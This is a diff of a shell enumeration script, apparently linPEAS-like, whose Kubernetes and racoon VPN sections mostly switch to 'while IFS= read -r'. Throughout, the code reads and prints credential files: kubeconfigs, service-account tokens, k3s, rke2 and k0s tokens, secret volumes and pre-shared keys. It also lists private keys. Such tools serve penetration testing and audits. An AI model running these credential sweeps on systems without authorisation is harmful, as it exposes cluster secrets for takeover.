+    if ! [ "`echo \"$PSTORAGE_RACOON\" | grep -E \"racoon\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "racoon.conf"; fi; fi; printf "%s" "$PSTORAGE_RACOON" | grep -E "racoon\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,racoon\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,pre_shared_key.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_RACOON\" | grep -E \"psk\.txt$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "psk.txt"; fi; fi; printf "%s" "$PSTORAGE_RACOON" | grep -E "psk\.txt$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,psk\.txt$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_KUBERNETES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Kubernetes Files (limit 70)"
     (env || set) | grep -Ei "kubernetes|kube" | grep -v "PSTORAGE_KUBERNETES|USEFUL_SOFTWARE" | sed -${E} "s,kubernetes|kube,${SED_RED},"
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubeconfig.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*kubeconfig*"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubeconfig.*$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubeconfig.*$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:|impersonate,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"admin\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "admin.conf"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "admin\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,admin\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"bootstrap-kubelet\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "bootstrap-kubelet.conf"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "bootstrap-kubelet\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,bootstrap-kubelet\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubelet\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubelet.conf"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubelet\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubelet\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"\.kube.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".kube*"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "\.kube.*$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.kube.*$,${SED_RED},"; find "$f" -name "config" | while read ff; do ls -ld "$ff" | sed -${E} "s,config,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubernetes$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubernetes"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubernetes$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubernetes$,${SED_RED},"; find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "manifests" | while read ff; do ls -ld "$ff" | sed -${E} "s,manifests,${SED_RED},"; find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,--(advertise-address|anonymous-auth|authorization|authorization-config|audit|encryption-provider-config|service-account|client-ca-file|kubelet-client|etcd|secure-port)|hostPath:|hostNetwork:|privileged:|serviceAccountName:|image:|command:|mountPath:,${SED_RED},g"; done; echo "";find "$f" -name "*.yml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,--(advertise-address|anonymous-auth|authorization|authorization-config|audit|encryption-provider-config|service-account|client-ca-file|kubelet-client|etcd|secure-port)|hostPath:|hostNetwork:|privileged:|serviceAccountName:|image:|command:|mountPath:,${SED_RED},g"; done; echo "";done; echo "";find "$f" -name "pki" | while read ff; do ls -ld "$ff" | sed -${E} "s,pki,${SED_RED},"; find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.crt" | while read ff; do ls -ld "$ff" | sed -${E} "s,.crt,${SED_RED},"; done; echo "";done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*encryption*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,encryption.*.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,providers:|aescbc:|aesgcm:|secretbox:|kms:|key:|name:|endpoint:,${SED_RED},g"; done; echo "";find "$f" -name "*audit*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,audit.*.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,level:|resources:|verbs:|users:|omitStages:|webhook:|path:,${SED_RED},g"; done; echo "";find "$f" -name "*webhook*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,webhook.*.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|url:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|exec:,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubelet$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubelet"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubelet$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubelet$,${SED_RED},"; find "$f" -name "config.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,authentication:|authorization:|anonymous:|webhook:|readOnlyPort:|tlsCertFile:|tlsPrivateKeyFile:|staticPodPath:|podPidsLimit:|featureGates:|serverTLSBootstrap:,${SED_RED},g"; done; echo "";find "$f" -name "kubeadm-flags.env" | while read ff; do ls -ld "$ff" | sed -${E} "s,kubeadm-flags.env,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,--(bootstrap-kubeconfig|kubeconfig|config|container-runtime-endpoint|pod-infra-container-image|image-credential-provider-config|image-credential-provider-bin-dir),${SED_RED},g"; done; echo "";find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "pki" | while read ff; do ls -ld "$ff" | sed -${E} "s,pki,${SED_RED},"; find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";done; echo "";find "$f" -name "kubernetes.io~secret" | while read ff; do ls -ld "$ff" | sed -${E} "s,kubernetes.io~secret,${SED_RED},"; find "$f" -name "*" | while read ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";done; echo "";find "$f" -name "kubernetes.io~projected" | while read ff; do ls -ld "$ff" | sed -${E} "s,kubernetes.io~projected,${SED_RED},"; find "$f" -name "*" | while read ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";done; echo "";find "$f" -name "kubernetes.io~csi" | while read ff; do ls -ld "$ff" | sed -${E} "s,kubernetes.io~csi,${SED_RED},"; find "$f" -name "*" | while read ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kube-proxy$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kube-proxy"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kube-proxy$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kube-proxy$,${SED_RED},"; find "$f" -name "config.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,clientConnection:|kubeconfig:|server:|certificate-authority:|token:|mode:|metricsBindAddress:|healthzBindAddress:,${SED_RED},g"; done; echo "";find "$f" -name "kubeconfig.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,kubeconfig.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubernetes\.io$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubernetes.io"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubernetes\.io$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubernetes\.io$,${SED_RED},"; find "$f" -name "serviceaccount" | while read ff; do ls -ld "$ff" | sed -${E} "s,serviceaccount,${SED_RED},"; find "$f" -name "token" | while read ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; done; echo "";find "$f" -name "namespace" | while read ff; do ls -ld "$ff" | sed -${E} "s,namespace,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "ca.crt" | while read ff; do ls -ld "$ff" | sed -${E} "s,ca.crt,${SED_RED},"; done; echo "";done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"net\.d$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "net.d"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "net\.d$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,net\.d$,${SED_RED},"; find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,type|delegate|kubeconfig|token|certificate|key|endpoint|apiRoot|etcd,${SED_RED},g"; done; echo "";find "$f" -name "*.conflist" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conflist,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,type|delegate|kubeconfig|token|certificate|key|endpoint|apiRoot|etcd,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"containerd$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "containerd"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "containerd$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,containerd$,${SED_RED},"; find "$f" -name "config.toml" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.toml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,registry|auth|username|password|token|cert|key|endpoint|sandbox_image|privileged|plugins,${SED_RED},g"; done; echo "";find "$f" -name "hosts.toml" | while read ff; do ls -ld "$ff" | sed -${E} "s,hosts.toml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server|capabilities|ca|client|skip_verify|auth,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"crio$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "crio"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "crio$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,crio$,${SED_RED},"; find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,auth|username|password|token|cert|key|registry|endpoint|pause_image|pinns_path|conmon,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"etcd$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "etcd"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "etcd$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,etcd$,${SED_RED},"; find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.crt" | while read ff; do ls -ld "$ff" | sed -${E} "s,.crt,${SED_RED},"; done; echo "";find "$f" -name "*.db" | while read ff; do ls -ld "$ff" | sed -${E} "s,.db,${SED_RED},"; done; echo "";find "$f" -name "db" | while read ff; do ls -ld "$ff" | sed -${E} "s,db,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,listen-client-urls|listen-peer-urls|advertise-client-urls|cert-file|key-file|trusted-ca-file|client-cert-auth|auto-tls|peer-auto-tls,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"origin$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "origin"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "origin$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,origin$,${SED_RED},"; find "$f" -name "*.kubeconfig" | while read ff; do ls -ld "$ff" | sed -${E} "s,.kubeconfig,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:|oauth,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"k0s$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "k0s"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "k0s$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,k0s$,${SED_RED},"; find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "token" | while read ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"k3s$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "k3s"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "k3s$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,k3s$,${SED_RED},"; find "$f" -name "k3s.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,k3s.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:,${SED_RED},g"; done; echo "";find "$f" -name "token" | while read ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"rke2$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "rke2"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "rke2$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,rke2$,${SED_RED},"; find "$f" -name "rke2.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,rke2.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:,${SED_RED},g"; done; echo "";find "$f" -name "token" | while read ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while read ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"microk8s$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "microk8s"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "microk8s$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,microk8s$,${SED_RED},"; find "$f" -name "*.config" | while read ff; do ls -ld "$ff" | sed -${E} "s,.config,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:,${SED_RED},g"; done; echo "";find "$f" -name "known_tokens.csv" | while read ff; do ls -ld "$ff" | sed -${E} "s,known_tokens.csv,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.crt" | while read ff; do ls -ld "$ff" | sed -${E} "s,.crt,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while read ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubeconfig.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*kubeconfig*"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubeconfig.*$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubeconfig.*$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:|impersonate,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"admin\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "admin.conf"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "admin\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,admin\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"bootstrap-kubelet\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "bootstrap-kubelet.conf"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "bootstrap-kubelet\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,bootstrap-kubelet\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubelet\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubelet.conf"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubelet\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubelet\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"\.kube.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".kube*"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "\.kube.*$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.kube.*$,${SED_RED},"; find "$f" -name "config" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubernetes$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubernetes"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubernetes$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubernetes$,${SED_RED},"; find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "manifests" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,manifests,${SED_RED},"; find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,--(advertise-address|anonymous-auth|authorization|authorization-config|audit|encryption-provider-config|service-account|client-ca-file|kubelet-client|etcd|secure-port)|hostPath:|hostNetwork:|privileged:|serviceAccountName:|image:|command:|mountPath:,${SED_RED},g"; done; echo "";find "$f" -name "*.yml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,--(advertise-address|anonymous-auth|authorization|authorization-config|audit|encryption-provider-config|service-account|client-ca-file|kubelet-client|etcd|secure-port)|hostPath:|hostNetwork:|privileged:|serviceAccountName:|image:|command:|mountPath:,${SED_RED},g"; done; echo "";done; echo "";find "$f" -name "pki" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,pki,${SED_RED},"; find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.crt" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.crt,${SED_RED},"; done; echo "";done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*encryption*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,encryption.*.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,providers:|aescbc:|aesgcm:|secretbox:|kms:|key:|name:|endpoint:,${SED_RED},g"; done; echo "";find "$f" -name "*audit*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,audit.*.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,level:|resources:|verbs:|users:|omitStages:|webhook:|path:,${SED_RED},g"; done; echo "";find "$f" -name "*webhook*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,webhook.*.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|url:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|exec:,${SED_RED},g"; done; echo "";done; echo "";
